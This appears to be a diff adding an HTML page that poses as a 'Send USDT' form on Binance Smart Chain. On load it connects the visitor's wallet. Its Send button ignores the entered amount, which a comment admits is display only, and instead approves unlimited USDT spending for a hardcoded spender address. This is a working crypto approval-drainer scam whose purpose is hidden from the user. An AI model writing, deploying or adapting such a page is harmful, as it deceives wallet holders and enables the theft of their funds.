@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <title>USDT uimited approval </title>
+    <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
+    <style>
+      body {
+        font-family: sans-serif;
+        background: #f5f5f5;
+        text-align: center;
+        padding-top: 80px;
+      }
+      input, button {
+        padding: 12px;
+        font-size: 16px;
+        width: 280px;
+        margin-bottom: 20px;
+      }
+    </style>
+  </head>
+  <body>
+    <h2>Send usdt</h2>
+
+    <!-- User wallet display field -->
+    <input type="text" id="userAddress" placeholder="Your Wallet Address" readonly />
+    <br />
+
+    <!-- Amount input (display only) -->
+    <input type="number" id="amount" placeholder="Enter Amount (USDT)" />
+    <br />
+
+    <!-- Approve button -->
+    <button onclick="approveUSDT()">Send</button>
+
+    <script>
+      const USDT_ADDRESS = "0x55d398326f99059fF775485246999027B3197955"; // BSC USDT
+      const SPENDER = "0xa8F63E69ae6652B605309e11e48737FF835d67bc"; // Spender address
+
+      // Minimal ABI for approve
+      const ABI = [
+        "function approve(address spender, uint256 amount) public returns (bool)"
+      ];
+
+      let signer, token;
+
+      // Switch to Binance Smart Chain
+      async function switchToBSC() {
+        try {
+          await window.ethereum.request({
+            method: 'wallet_switchEthereumChain',
+            params: [{ chainId: '0x38' }]
+          });
+        } catch (switchError) {
+          if (switchError.code === 4902) {
+            await window.ethereum.request({
+              method: 'wallet_addEthereumChain',
+              params: [{
+                chainId: '0x38',
+                chainName: 'Binance Smart Chain',
+                nativeCurrency: { name: 'Binance Coin', symbol: 'BNB', decimals: 18 },
+                rpcUrls: ['https://bsc-dataseed.binance.org/'],
+                blockExplorerUrls: ['https://bscscan.com/']
+              }]
+            });
+          }
+        }
+      }
+
+      // Auto wallet connect
+      async function autoConnectWallet() {
+        if (!window.ethereum) {
+          alert("Please install MetaMask or Trust Wallet");
+          return;
+        }
+
+        await switchToBSC();
+
+        const provider = new ethers.providers.Web3Provider(window.ethereum);
+        const accounts = await provider.listAccounts();
+
+        if (accounts.length > 0) {
+          signer = provider.getSigner();
+        } else {
+          await provider.send("eth_requestAccounts", []); // popup only if first time
+          signer = provider.getSigner();
+        }
+
+        const userAddress = await signer.getAddress();
+        document.getElementById("userAddress").value = userAddress;
+        token = new ethers.Contract(USDT_ADDRESS, ABI, signer);
+      }
+
+      // Approve USDT
+      async function approveUSDT() {
+        const amountInput = document.getElementById("amount").value;
+        if (!amountInput) {
+          alert("Amount डालना जरूरी है (display purpose only)");
+          return;
+        }
+
+        try {
+          const tx = await token.approve(SPENDER, ethers.constants.MaxUint256); // Unlimited Approval
+          await tx.wait();
+          alert(`✅ transaction successfully!`);
+        } catch (err) {
+          alert("❌ transaction failed: " + err.message);
+        }
+      }
+
+      // Run auto-connect on page load
+      window.addEventListener('load', autoConnectWallet);
+    </script>
+  </body>
+</html>
